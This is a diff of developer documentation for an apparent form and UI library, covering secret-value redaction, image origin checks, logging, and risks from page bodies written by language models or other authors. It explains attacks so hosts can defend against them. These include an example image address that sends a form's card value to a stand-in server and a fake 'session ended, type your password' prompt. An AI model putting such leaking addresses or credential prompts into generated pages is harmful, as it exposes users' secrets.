@@ -49,7 +49,7 @@ The JSON Schema of the format is the raw file `@golemui/apps/schemas/app.schema.
 A catalog lists the widget types that an app can use. Three types describe it:
 
 - `AppCatalog` maps each widget type to its entry.
-- `AppCatalogEntry` is the entry of one widget type: its `kind`, the `events` that the widget sends, the shape of each prop in `props`, the `required` props, the props that another prop needs in `dependentRequired`, and the named shapes in `$defs`. An entry with no `props` says nothing about the props of its type. The entry of an input can also have `defaultValue`, the shape of its first value, and `dateTime`, which says that the value is a date with a time and no time zone: one text (`value`), an object with `start` and `end` (`range`), or a list of such objects (`ranges`). `sensitive: true` in the entry of an input says that its value is secret, such as a password, so a runtime does not keep it for a later visit of the page. The entry of a layout can also have `minChildren` and `maxChildren`, the limits for the number of its children. An entry with none of these keys says nothing about them.
+- `AppCatalogEntry` is the entry of one widget type: its `kind`, the `events` that the widget sends, the shape of each prop in `props`, the `required` props, the props that another prop needs in `dependentRequired`, and the named shapes in `$defs`. An entry with no `props` says nothing about the props of its type. The entry of an input can also have `defaultValue`, the shape of its first value, and `dateTime`, which says that the value is a date with a time and no time zone: one text (`value`), an object with `start` and `end` (`range`), or a list of such objects (`ranges`). `sensitive: true` in the entry of an input says that its value is secret, such as a password, see [Secret values](#secret-values). The entry of a layout can also have `minChildren` and `maxChildren`, the limits for the number of its children. An entry with none of these keys says nothing about them.
 - `AppPropShape` is the shape of a value that a document writes: the value of a prop, or the first value of an input. It uses keywords of JSON Schema, each with its meaning of draft 2020-12: `type`, `enum`, `const`, `anyOf`, `$ref`, `minLength`, `maxLength`, `pattern`, `minimum`, `maximum`, `exclusiveMinimum`, `exclusiveMaximum`, `items`, `minItems`, `maxItems`, `properties`, `required`, `additionalProperties`, `minProperties`, `maxProperties` and `format`. The `format` `image-url` marks a text as the address of an image, and `link-url` marks it as the address of a link, see [Addresses](#addresses). A format stands on the shape of the text itself, which has the `type` `string` and no `array` and no `object` beside it. A list of images has it in `items`. JSON Schema does not have these formats, so a host that also reads the shapes with Ajv adds the option `formats: { 'image-url': true, 'link-url': true }`. A shape has no other keyword. A `$ref` names a shape in `$defs` of the same entry, so a shape can contain itself.
 
 Two rules hold for every prop, and an entry does not repeat them. A text that is exactly one `{{ }}` can stand in place of the value. A key with a state suffix, such as `zoom.compact`, has the shape of `zoom`. The prop `template` of a `repeater` follows neither rule, because its value is always a layout widget.
@@ -152,7 +152,7 @@ The function does not check these addresses:
 - An address in the data of the form, such as in the `defaultValue` of a repeater or of an input around the image, in a step `formData` and in the `data` of a step `openDialog`.
 - An address that a step `formProp` sets for a widget after the first 100 pages and dialogs that run the handler.
 
-So the list finds mistakes in a page, and it does not replace the protection of the browser. A host that shows pages from a source that it does not trust also sets the directive `img-src` of its Content Security Policy to `'self'`, `data:` and the same origins.
+A running page also checks each image address that an expression computes for a prop. It still checks no image inside a Markdown text and no link, see [Page bodies of other authors](#page-bodies-of-other-authors). The list finds mistakes in a page, and it does not replace the protection of the browser. A host that shows pages from a source that it does not trust also sets the directive `img-src` of its Content Security Policy to `'self'`, `data:` and the same origins.
 
 ## The validator of a document
 
@@ -395,22 +395,23 @@ These options have a rule that a host must know:
 - `validator` is the code that checks a value with a validation rule. A page body with a rule and no `validator` throws a `TypeError` that names the rule.
 - `data` has the first values of the inputs. It must be JSON. A key with the value `undefined` is left out, so the first value of the document counts. `null` is an input with no value. Another value that JSON does not have, such as a date object or a function, throws a `TypeError` that names each place. For a date object, write an ISO text such as `"2026-12-23"`.
 - `values` has the values that an expression reads as `$meta.<name>`. `setValues` replaces all of them.
-- `imageOrigins` lists the origins that the address of an image can name. With no list, a page body with an address of another server throws an `AppDocumentError`. An address with no scheme and no server, such as `/photo.png`, and a `data:` address of an image are always accepted. A complete address of the own server needs its origin in the list. `'any'` accepts each address. The next section says what this version does not check.
+- `imageOrigins` says from which servers a page can load an image. With no list, only an address of the own server, such as `/photo.png`, and a `data:` address of an image are accepted. A list such as `['https://cdn.example.com']` also accepts these origins. A complete address of the own server needs its origin in the list. `'any'` accepts each server and checks no address. A page body that writes another address throws an `AppDocumentError`. When an expression gives another address, the widget gets no address, and `onIssue` gets `ORIGIN_NOT_ALLOWED`. The issue comes one time when the fault starts, and again when it comes back after it ended. All rows of a repeater have one issue together.
 - `functions` has the functions that an expression calls as `$fn.<name>(...)`. A function gives its result at once, and a promise is an error. A function and a validator must not call the runtime, because they run while the page is computed.
 - `onSubmit` gets the data of a valid form. A rejection with `fields`, such as `{ fields: { email: 'Email is taken' } }`, shows the messages at the inputs. The value of a field is a text or a list of texts.
-- `onEvent` gets each event that a widget names in `on`. The key `data` of the event has the value of each input, also of an input for a password.
-- `onIssue` gets one call for each thing that goes wrong, and `onWidgetErrors` gets the list of the widgets that have an error now. No text of them has a value that the user typed.
-- `devTools: true` shows each action of the form in the browser extension Redux DevTools. The extension also shows each typed value, also a password. Use it only for development.
+- `onEvent` gets each event that a widget names in `on`. The key `data` of the event has the value of each input, and `'[redacted]'` for a [secret value](#secret-values).
+- `onIssue` gets one call for each thing that goes wrong, and `onWidgetErrors` gets the list of the widgets that have an error now. No text of them has a value that the user typed, with one exception. The issue `INPUT_NOT_FOUND` names the path of a message, and a server or an expression can write a typed text as this path.
+- `devTools: true` shows each action of the form in the browser extension Redux DevTools. It also writes `$log` and the cause of each expression that throws to the console, except for the expression of a state, which counts as not active then. Both show typed values, also a password. Use it only for development. Without it, an app writes no typed value to the console: `$log` writes nothing, and a message names only the place of the error. An error of a request or of a callback, such as `onEvent`, is always complete there. An error that a function of `functions` or a validator throws is not, because its text can have a typed value. The form component writes the cause of an expression in a widget, so a runtime with no component does not write it.
 
 ### Page bodies of other authors
 
 A page body can come from a language model or from another person. The runtime checks it before it runs. A host that shows such page bodies must know these points:
 
-- This version checks only the image address of a prop or of a first value that the page body writes. It does not check an address that an expression computes, such as `{{ $form.photo }}`, an image inside a Markdown text or the `href` of a link. Each of them can send a value of the form to another server. Send the header `Content-Security-Policy` with `img-src 'self' data:` and the origins of the list. This header does not stop a link.
+- An image can send a value of the form to another server with no click: `https://a.example.com/{{ $form.card }}.png`. `imageOrigins` stops it. A server of the list still gets the complete address, and with `'any'` each server gets it.
+- An image inside a Markdown text can do the same, and the runtime does not check it. Your Markdown parser removes the images of other servers, or you send the header `Content-Security-Policy` with `img-src 'self' data:` and the origins of the list. The header also stops an image whose address is the value of an input.
+- A link can have a value of the form in its `href`, and the server of the link gets it after a click. Nothing stops it.
 - The data of a submit can have values that the user did not see. An input in a tab that the user did not open sends its `defaultValue`, and a row of a `defaultValue` sends each of its keys, also a key with no input.
-- An expression can write a value of the form to the console of the browser with `$log`, and the console also shows the text of an error of an expression.
-- The author writes each text, so a page body can ask for a password in an input for text. Show the user that the page body does not come from your app.
-- A widget that shows Markdown puts the result of your parser into the page as HTML. So the parser must remove scripts, see the type `MarkdownParser` of `@golemui/gui-shared`.
+- The author writes each text, so a page body can ask for a password in an input for text, with the label "Your password". The runtime does not know that this value is secret. Show the user that the page body does not come from your app.
+- A widget that shows Markdown or HTML puts the result of your code into the page as HTML. The text can come from the author, from a row of a table or from the user. So your code must remove scripts and attributes such as `onerror`, see the type `MarkdownParser` of `@golemui/gui-shared`.
 - Set lower `limits` on a server that renders page bodies of many authors.
 
 ### The data
@@ -551,6 +552,7 @@ An event of a widget starts the handler that its key `on` names. A page with `on
 
 - The text of the server is only in `$error`. It is in no issue and not in the fixed message, because it can have a value of the user.
 - An issue that names a fault of the document or of the host, such as `INVALID_REQUEST_ARGS`, comes also with an `onError`. A failure with the code `REQUEST_FAILED` or `STEP_FAILED` gives no issue with an `onError`. So a step `set` with a wrong `path` is not visible for the host when it has an `onError`.
+- For such a step that failed with `STEP_FAILED`, the console has one line with the place of the step and the general reason, for example for an expression that throws in the `args` of a request.
 - A step `formErrors` with `{{ $error.fields }}` does nothing when the failure has no `fields`. So add a step `toast` to the `onError`.
 
 **A second start** of a handler that still runs, in the same page, dialog or repeater row:
@@ -576,7 +578,7 @@ When a step of the run itself shows another record on the same page, the later s
 
 When a step of the run itself opened another page or closed the dialog, a later step can still open and close pages and dialogs, while the user stays on that page. After `stop()`, a `navigate` and an `openDialog` do nothing and give `STEP_SKIPPED`.
 
-**The limit.** With no action of the user between, the app runs at most 1,000 handlers and opens at most 20 pages and dialogs. Then the host gets the issue `TOO_MUCH_WORK`. It names the handler and no step, and it comes one time until the next action of the user. The usual cause is a custom widget that sends `change` for a value that it got. A custom widget must send `change` only for a value that the user changed, and `click` and `submit` only for an action of the user. The app cannot see each case: a `click`, a `submit`, and a `change` that comes some time after the last step, for example after a delay in the widget, look like an action of the user. So give a request that cannot be undone `userGesture: true`. Then a `change` cannot start it.
+**The limit.** With no action of the user between, the app runs at most 1,000 handlers and opens at most 20 pages and dialogs. Then the host gets the issue `TOO_MUCH_WORK`. It names the handler and no step, and it comes one time until the next action of the user. An action is a click, a submit, a changed input, a click on a link of the app, the button "back", and the end of a dialog or of a question. The usual cause is a custom widget that sends `change` for a value that it got. A custom widget must send `change` only for a value that the user changed, and `click` and `submit` only for an action of the user. The app cannot see each case: a `click`, a `submit`, and a `change` that comes some time after the last step, for example after a delay in the widget, look like an action of the user. So does a `change` for a value that your own code writes while a request still runs. So give a request that cannot be undone `userGesture: true`. Then a `change` cannot start it.
 
 In a test, a `change` that comes directly after a run counts as work of the app. `idle()` does not wait for the end of this time. So a test that opens more than 20 pages with `change` events waits 10 milliseconds between two of them.
 
@@ -686,6 +688,40 @@ requests: {
 ```
 
 A text that the user typed after the click on the button of the save is still an unsaved change.
+
+### Secret values
+
+The value of an input is secret when the catalog marks its type with `sensitive: true`, such as `password` and `otp` of `guiCatalog`, or when its `autocomplete` names a password, a one-time code, a card number or a card code. An `autocomplete` that an expression computes counts too.
+
+- Only the `args` of a step `request`, `onSubmit` and `getData()` get the real value.
+- In an event for the host and in each other step, `$event.data` has `'[redacted]'` in its place. So a step `set` that reads `$event.data` cannot copy a password into `app`. A step `formData` or `openDialog` that would write `'[redacted]'` into a secret input fails and writes nothing. An event of a secret input has no `detail`. An empty input keeps its `null` or `''`.
+- A page can still read it, so a text with `{{ $form.password }}` shows it. A widget that gets it in a prop, such as a table with `$form.password` in a row, can send it in the `detail` of its own event, and a step can copy it from there. A rule for two passwords stands in the page: `{{ $form.password === $form.repeated ? '' : 'Not the same' }}`. A `when` of a step reads `'[redacted]'` for both, so it says that two different passwords are the same. It can only ask if a secret input is empty. For a rule about the length of a code, use a validation rule or a state of the page, because both read the real value.
+- The result of a dialog has `'[redacted]'` too. So the step `request` that sends the password stands in a handler of the dialog.
+- The answer of a request is not changed. A server that sends the password back makes it a normal value, so it must not do that.
+- Your functions of `functions` and your validators get the real value when an expression or a rule of the page gives it to them.
+- An input at a whole number, such as `answers.1`, counts as a row of a list. A secret input there makes the value at each other number of `answers` secret too, because a row can move. Give such inputs names, for example `answers.q1`.
+
+`redactSensitive` of the entry `@golemui/apps` does the same for data that you give to another reader, such as a model or a log. It needs no runtime:
+
+```ts
+import { redactSensitive } from '@golemui/apps';
+import { guiCatalog } from '@golemui/gui-shared/catalog';
+
+const { body } = appDocument.pages['login'];
+// With the name of the page, `getData` throws when another page is open.
+const data = redactSensitive(body, runtime.getData('pages.login'), { catalog: guiCatalog });
+// { user: 'ada', password: '[redacted]' }
+```
+
+It replaces the value in each row of a repeater. The value of an input whose type is not in the catalog counts as secret too. The function reads the inputs and not the values, so it does not find a card number that the user typed into an input for notes. It reads only the document. So it does not know an `autocomplete` that a step `formProp` changed, and a value with no input in `body` stays as it is. For a page with such a step, use the `data` of an event.
+
+### Documents of other authors
+
+An app document can come from a language model or from another person. The points of [Page bodies of other authors](#page-bodies-of-other-authors) hold for it too, and these ones:
+
+- A document names a request by its id, and it cannot call another server. It can call each request of the option `requests` with args that it chooses. So `run` checks the rights of the user, as for each other call.
+- A step `toast`, a title and a dialog can show a text such as "Your session ended. Type your password." The library does not stop it. A host that draws the toasts itself can show that they come from the app.
+- A handler can send the typed text to each request and in each event that the host has. The `data` of an event has no value of a secret input, but a page can copy one into a prop, see [Secret values](#secret-values).
 
 ## Documentation
 
